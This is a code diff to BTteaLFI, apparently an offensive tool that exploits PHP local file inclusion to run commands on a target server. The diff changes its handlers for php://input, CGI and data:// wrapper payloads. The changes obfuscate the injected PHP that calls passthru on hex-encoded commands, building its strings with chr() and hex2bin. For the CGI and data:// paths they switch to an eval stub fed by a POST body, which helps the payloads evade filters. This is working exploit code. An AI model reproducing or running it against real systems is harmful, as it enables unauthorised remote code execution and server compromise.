@@ -1,5 +1,5 @@
 # BTteaLFI
-# Copyright (C) 2024-2025 BTtea
+# Copyright (C) 2024-2027 BTtea
 #
 # This file is licensed under GPLv2. See LICENSE.txt for details.
 
@@ -59,13 +59,16 @@ class PhpInputHandler(BaseRceHandler):
 
     def execute(self, cmd):
         hex_cmd = cmd.encode().hex()
+        hex_chr = self._php_chr(hex_cmd)
         exec_code = self._php_exec_code(
             self._exec_func or 'passthru',
-            f'hex2bin("{hex_cmd}")')
+            f'hex2bin({hex_chr})')
+        pre = self._php_chr(self.prefix_marker)
+        suf = self._php_chr(self.suffix_marker)
         php_code = (
-            f'<?php echo "{self.prefix_marker}";'
+            f'<?php echo {pre};'
             f'{exec_code};'
-            f'echo "{self.suffix_marker}";die;?>')
+            f'echo {suf};die;?>')
 
         resp = self._send_lfi(
             'php://input',
@@ -139,15 +142,9 @@ class CgiHandler(BaseRceHandler):
         return self._execute_data(cmd, base_url)
 
     def _execute_data(self, cmd, base_url):
-        hex_cmd = cmd.encode().hex()
-        exec_code = self._php_exec_code(
-            self._exec_func or 'passthru',
-            f'hex2bin("{hex_cmd}")')
-        php_code = (
-            f'<?php echo"{self.prefix_marker}";'
-            f'{exec_code};'
-            f'echo"{self.suffix_marker}";die;?>')
-        b64 = base64.b64encode(php_code.encode()).decode()
+        from urllib.parse import quote
+        stub = self._eval_stub()
+        b64 = base64.b64encode(stub.encode()).decode()
         safe_b64 = (b64.replace('+', '%2B')
                        .replace('/', '%2F')
                        .replace('=', '%3D'))
@@ -157,8 +154,15 @@ class CgiHandler(BaseRceHandler):
             value, need_url_include=True)
         exploit_url = f'{base_url}?{query}'
 
+        post_param = self._build_eval_post(cmd)
         self.logger.payload(exploit_url)
-        resp = self.client.send_request(url_override=exploit_url)
+        resp = self.client.send_request(
+            url_override=exploit_url,
+            method_override='POST',
+            post_override=post_param,
+            extra_headers={
+                'Content-Type':
+                'application/x-www-form-urlencoded'})
         if resp == 'Q':
             return 'Q'
         if not resp or resp == '':
@@ -167,13 +171,16 @@ class CgiHandler(BaseRceHandler):
 
     def _execute_input(self, cmd, base_url):
         hex_cmd = cmd.encode().hex()
+        hex_chr = self._php_chr(hex_cmd)
         exec_code = self._php_exec_code(
             self._exec_func or 'passthru',
-            f'hex2bin("{hex_cmd}")')
+            f'hex2bin({hex_chr})')
+        pre = self._php_chr(self.prefix_marker)
+        suf = self._php_chr(self.suffix_marker)
         php_code = (
-            f'<?php echo"{self.prefix_marker}";'
+            f'<?php echo {pre};'
             f'{exec_code};'
-            f'echo"{self.suffix_marker}";die;?>')
+            f'echo {suf};die;?>')
 
         query = self._build_cgi_query(
             'php://input', need_url_include=True)
@@ -209,23 +216,10 @@ class DataWrapperHandler(BaseRceHandler):
         return False
 
     def execute(self, cmd):
-        hex_cmd = cmd.encode().hex()
-        exec_code = self._php_exec_code(
-            self._exec_func or 'passthru',
-            f'hex2bin("{hex_cmd}")')
-        php_code = (
-            f'<?php echo "{self.prefix_marker}";'
-            f'{exec_code};'
-            f'echo "{self.suffix_marker}";die;?>')
-        b64 = base64.b64encode(php_code.encode()).decode()
+        stub = self._eval_stub()
+        b64 = base64.b64encode(stub.encode()).decode()
         safe_b64 = (b64.replace('+', '%2B')
                        .replace('/', '%2F')
                        .replace('=', '%3D'))
-        payload = f'data://text/plain;base64,{safe_b64}'
-
-        resp = self._send_lfi(payload)
-        if resp == 'Q':
-            return 'Q'
-        if resp is None:
-            return None
-        return self._extract_output(resp.body)
+        lfi_path = f'data://text/plain;base64,{safe_b64}'
+        return self._send_eval_lfi(lfi_path, cmd)
